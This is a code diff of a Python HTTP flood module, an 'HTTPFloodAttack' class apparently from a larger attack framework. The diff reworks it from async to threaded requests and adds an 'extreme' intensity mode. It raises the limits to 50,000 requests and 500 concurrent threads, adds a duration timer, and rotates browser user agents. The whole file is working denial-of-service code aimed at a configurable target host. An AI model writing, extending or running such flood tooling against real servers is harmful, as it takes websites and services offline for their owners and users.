@@ -7,8 +7,8 @@ Sends multiple HTTP requests to overwhelm the target server
 import time
 import random
 import string
-import aiohttp
-import asyncio
+import requests
+import threading
 from typing import Dict, Any
 from .base_attack import BaseAttack
 
@@ -17,7 +17,7 @@ class HTTPFloodAttack(BaseAttack):
     
     def __init__(self):
         super().__init__()
-        self.session = None
+        self.threads = []
         self.user_agents = [
             'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36',
             'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36',
@@ -34,25 +34,38 @@ class HTTPFloodAttack(BaseAttack):
     
     def get_parameters(self) -> Dict[str, Any]:
         return {
+            'attack_intensity': {
+                'type': 'select',
+                'default': 'medium',
+                'options': ['low', 'medium', 'high', 'extreme'],
+                'description': 'Attack intensity level (affects request count and concurrency)'
+            },
+            'duration': {
+                'type': 'int',
+                'default': 60,
+                'min': 10,
+                'max': 3600,
+                'description': 'Attack duration in seconds (0 = until manual stop)'
+            },
             'request_count': {
                 'type': 'int',
                 'default': 1000,
                 'min': 100,
-                'max': 10000,
+                'max': 50000,
                 'description': 'Number of requests to send'
             },
             'concurrent_requests': {
                 'type': 'int',
                 'default': 50,
                 'min': 10,
-                'max': 200,
+                'max': 500,
                 'description': 'Number of concurrent requests'
             },
             'request_delay': {
                 'type': 'float',
                 'default': 0.01,
                 'min': 0.001,
-                'max': 1.0,
+                'max': 5.0,
                 'description': 'Delay between requests (seconds)'
             },
             'method': {
@@ -70,76 +83,99 @@ class HTTPFloodAttack(BaseAttack):
             }
         }
     
+    def _apply_intensity_settings(self, intensity: str, base_count: int, base_concurrent: int, base_delay: float):
+        """Apply intensity multipliers to attack parameters"""
+        intensity_settings = {
+            'low': {'count_multiplier': 0.5, 'concurrent_multiplier': 0.5, 'delay_multiplier': 2.0},
+            'medium': {'count_multiplier': 1.0, 'concurrent_multiplier': 1.0, 'delay_multiplier': 1.0},
+            'high': {'count_multiplier': 2.0, 'concurrent_multiplier': 2.0, 'delay_multiplier': 0.5},
+            'extreme': {'count_multiplier': 5.0, 'concurrent_multiplier': 3.0, 'delay_multiplier': 0.1}
+        }
+        
+        settings = intensity_settings.get(intensity, intensity_settings['medium'])
+        
+        adjusted_count = int(base_count * settings['count_multiplier'])
+        adjusted_concurrent = int(base_concurrent * settings['concurrent_multiplier'])
+        adjusted_delay = base_delay * settings['delay_multiplier']
+        
+        return adjusted_count, adjusted_concurrent, adjusted_delay
+    
     def _execute_attack(self) -> None:
         """Execute HTTP flood attack"""
         try:
-            # Get parameters
-            request_count = self.params.get('request_count', 1000)
-            concurrent_requests = self.params.get('concurrent_requests', 50)
-            request_delay = self.params.get('request_delay', 0.01)
-            method = self.params.get('method', 'GET')
-            payload_size = self.params.get('payload_size', 1024)
-            
-            # Create async event loop
-            loop = asyncio.new_event_loop()
-            asyncio.set_event_loop(loop)
-            
-            # Run the attack
-            loop.run_until_complete(
-                self._run_http_flood(
-                    request_count,
-                    concurrent_requests,
-                    request_delay,
-                    method,
-                    payload_size
-                )
+            # Apply intensity settings
+            intensity = self.params.get('attack_intensity', 'medium')
+            request_count, concurrent_requests, request_delay = self._apply_intensity_settings(
+                intensity,
+                self.params.get('request_count', 1000),
+                self.params.get('concurrent_requests', 50),
+                self.params.get('request_delay', 0.01)
             )
             
-            loop.close()
+            # Get other parameters
+            method = self.params.get('method', 'GET')
+            duration = self.params.get('duration', 0)
+            
+            # Set attack as running
+            self.is_running = True
+            self.stats['start_time'] = time.time()
+            
+            print(f"Starting HTTP flood attack on {self.target['host']}")
+            print(f"Parameters: {request_count} requests, {concurrent_requests} concurrent, {duration}s duration")
+            
+            # Start attack threads
+            requests_per_thread = max(1, request_count // concurrent_requests)
+            for i in range(concurrent_requests):
+                thread = threading.Thread(target=self._attack_worker, args=(requests_per_thread, method))
+                thread.daemon = True
+                thread.start()
+                self.threads.append(thread)
+            
+            # Stop after duration or default timeout
+            timeout_duration = duration if duration > 0 else 60  # Default 1 minute instead of 5
+            threading.Timer(timeout_duration, self.stop).start()
+            print(f"⏰ Attack will auto-stop after {timeout_duration} seconds")
             
         except Exception as e:
             self._add_error(f"HTTP flood execution error: {str(e)}")
+            self.is_running = False
+            self.stats['end_time'] = time.time()
     
-    async def _run_http_flood(self, request_count: int, concurrent_requests: int, 
-                             request_delay: float, method: str, payload_size: int):
-        """Run HTTP flood attack asynchronously"""
-        try:
-            # Create session
-            timeout = aiohttp.ClientTimeout(total=10)
-            async with aiohttp.ClientSession(timeout=timeout) as session:
-                self.session = session
+    def _attack_worker(self, requests_per_thread: int, method: str):
+        """Worker thread for sending requests"""
+        thread_id = threading.current_thread().ident
+        print(f"🚀 Starting attack worker thread {thread_id} for {requests_per_thread} requests")
+        
+        for i in range(requests_per_thread):
+            if not self.is_running:
+                print(f"🛑 Worker thread {thread_id} stopping (attack stopped)")
+                break
                 
-                # Create semaphore to limit concurrent requests
-                semaphore = asyncio.Semaphore(concurrent_requests)
+            # Additional safety check every 10 requests
+            if i % 10 == 0 and not self.is_running:
+                print(f"🛑 Worker thread {thread_id} stopping (safety check)")
+                break
                 
-                # Create tasks
-                tasks = []
-                for i in range(request_count):
-                    if not self.is_running:
-                        break
-                    
-                    task = asyncio.create_task(
-                        self._send_request(semaphore, method, payload_size)
-                    )
-                    tasks.append(task)
-                    
-                    # Add delay between task creation
-                    if request_delay > 0:
-                        await asyncio.sleep(request_delay)
-                
-                # Wait for all tasks to complete
-                if tasks:
-                    await asyncio.gather(*tasks, return_exceptions=True)
-                    
-        except Exception as e:
-            self._add_error(f"HTTP flood async error: {str(e)}")
-    
-    async def _send_request(self, semaphore: asyncio.Semaphore, method: str, payload_size: int):
-        """Send individual HTTP request"""
-        async with semaphore:
             try:
-                if not self.is_running:
-                    return
+                # Prepare URL
+                host = self.target['host']
+                path = self.target.get('path', '/')
+                
+                # Detect protocol from host URL
+                if host.startswith('https://'):
+                    protocol = 'https'
+                    port = self.target.get('port', 443)
+                    host = host.split('://', 1)[1]
+                elif host.startswith('http://'):
+                    protocol = 'http'
+                    port = self.target.get('port', 80)
+                    host = host.split('://', 1)[1]
+                else:
+                    # Use SSL flag or default to HTTP
+                    protocol = 'https' if self.target.get('use_ssl', False) else 'http'
+                    port = self.target.get('port', 443 if protocol == 'https' else 80)
+                
+                url = f"{protocol}://{host}:{port}{path}"
                 
                 # Prepare headers
                 headers = {
@@ -151,67 +187,99 @@ class HTTPFloodAttack(BaseAttack):
                     'Cache-Control': 'no-cache'
                 }
                 
-                # Prepare URL
-                protocol = 'https' if self.target.get('use_ssl', False) else 'http'
-                url = f"{protocol}://{self.target['host']}:{self.target['port']}"
-                
-                # Add path if specified
-                if self.target.get('path'):
-                    url += self.target['path']
-                
-                # Prepare payload for POST requests
-                data = None
-                if method == 'POST' and payload_size > 0:
-                    data = self._generate_payload(payload_size)
-                
-                # Send request
+                # Send request with better error handling
                 start_time = time.time()
+                try:
+                    response = requests.get(url, headers=headers, timeout=5, allow_redirects=False)
+                    response_time = (time.time() - start_time) * 1000
+                except requests.exceptions.ConnectionError as e:
+                    self.stats['failed_requests'] += 1
+                    self.stats['errors'].append(f"Connection error: {str(e)}")
+                    print(f"Connection error: {e}")
+                    continue
+                except requests.exceptions.Timeout as e:
+                    self.stats['failed_requests'] += 1
+                    self.stats['errors'].append(f"Timeout error: {str(e)}")
+                    print(f"Timeout error: {e}")
+                    continue
+                except requests.exceptions.RequestException as e:
+                    self.stats['failed_requests'] += 1
+                    self.stats['errors'].append(f"Request error: {str(e)}")
+                    print(f"Request error: {e}")
+                    continue
                 
-                if method == 'GET':
-                    async with self.session.get(url, headers=headers) as response:
-                        await self._handle_response(response, start_time)
-                elif method == 'POST':
-                    async with self.session.post(url, headers=headers, data=data) as response:
-                        await self._handle_response(response, start_time)
-                elif method == 'HEAD':
-                    async with self.session.head(url, headers=headers) as response:
-                        await self._handle_response(response, start_time)
+                # Update stats
+                self.stats['requests_sent'] += 1
+                self.stats['bytes_sent'] += len(response.content)
                 
-                # Update statistics
-                self._update_stats(packets=1, bytes=len(str(headers)) + (len(data) if data else 0))
+                # Limit response times array to prevent memory issues
+                if len(self.stats['response_times']) < 1000:
+                    self.stats['response_times'].append(response_time)
+                else:
+                    # Keep only last 500 entries
+                    self.stats['response_times'] = self.stats['response_times'][-500:]
+                    self.stats['response_times'].append(response_time)
+                
+                if response.status_code < 400:
+                    self.stats['successful_requests'] += 1
+                else:
+                    self.stats['failed_requests'] += 1
+                
+                # Track status codes
+                status = str(response.status_code)
+                if status in self.stats['status_codes']:
+                    self.stats['status_codes'][status] += 1
+                else:
+                    self.stats['status_codes'][status] = 1
+                
+                print(f"Request {self.stats['requests_sent']}: {response.status_code} ({response_time:.2f}ms)")
                 
             except Exception as e:
-                self._add_error(f"Request error: {str(e)}")
-    
-    async def _handle_response(self, response, start_time: float):
-        """Handle HTTP response"""
-        try:
-            response_time = (time.time() - start_time) * 1000  # Convert to milliseconds
+                self.stats['failed_requests'] += 1
+                self.stats['errors'].append(str(e))
+                print(f"Request error: {e}")
             
-            # Log response details
-            if response.status < 400:
-                # Successful response
-                pass
-            else:
-                # Error response
-                self._add_error(f"HTTP {response.status}: {response.reason}")
-                
-        except Exception as e:
-            self._add_error(f"Response handling error: {str(e)}")
-    
-    def _generate_payload(self, size: int) -> str:
-        """Generate random payload data"""
-        chars = string.ascii_letters + string.digits + string.punctuation
-        return ''.join(random.choice(chars) for _ in range(size))
+            # Small delay between requests
+            if self.params.get('request_delay', 0.01) > 0:
+                time.sleep(self.params.get('request_delay', 0.01))
+            
+            # Periodic memory cleanup every 100 requests
+            if i % 100 == 0 and i > 0:
+                import gc
+                gc.collect()
+                print(f"🧹 Memory cleanup at request {i}")
     
     def stop(self) -> None:
         """Stop the attack and cleanup"""
         super().stop()
+        self.stats['end_time'] = time.time()
         
-        # Close session if exists
-        if self.session:
-            try:
-                if not self.session.closed:
-                    asyncio.create_task(self.session.close())
-            except:
-                pass
+        print(f"🛑 Stopping HTTP Flood attack...")
+        print(f"📊 Total requests sent: {self.stats['requests_sent']}")
+        
+        # Set running flag to False to stop worker threads
+        self.is_running = False
+        
+        # Wait for all threads to finish
+        for i, thread in enumerate(self.threads):
+            if thread.is_alive():
+                print(f"⏳ Waiting for thread {i+1}/{len(self.threads)} to finish...")
+                thread.join(timeout=2)  # Wait max 2 seconds
+                if thread.is_alive():
+                    print(f"⚠️ Thread {i+1} still alive after timeout, forcing stop")
+        
+        # Clear threads list
+        self.threads.clear()
+        
+        # Clear large data structures
+        self.stats['response_times'].clear()
+        self.stats['errors'].clear()
+        self.stats['status_codes'].clear()
+        
+        # Force garbage collection
+        import gc
+        gc.collect()
+        
+        print(f"✅ Attack stopped and cleaned up")
+        print(f"🧹 Threads cleaned: {len(self.threads)}")
+        print(f"💾 Memory freed")
